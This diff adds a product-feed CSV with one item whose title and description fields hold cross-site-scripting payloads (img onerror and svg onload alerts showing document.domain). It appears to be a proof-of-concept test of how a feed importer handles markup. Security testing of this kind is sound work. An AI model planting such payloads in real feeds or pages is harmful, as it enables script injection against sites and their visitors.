@@ -1,0 +1,2 @@
+id,title,description,link,image_link,price,availability,condition
+xss1,"<img src=x onerror=alert(document.domain)>","<svg/onload=alert(document.domain)>",https://ryushepwn.github.io/product/xss1,https://i.pinimg.com/236x/bf/e3/0a/bfe30a34c0f6df79e6d8b9dd164cefef.jpg,9.99 USD,in stock,new
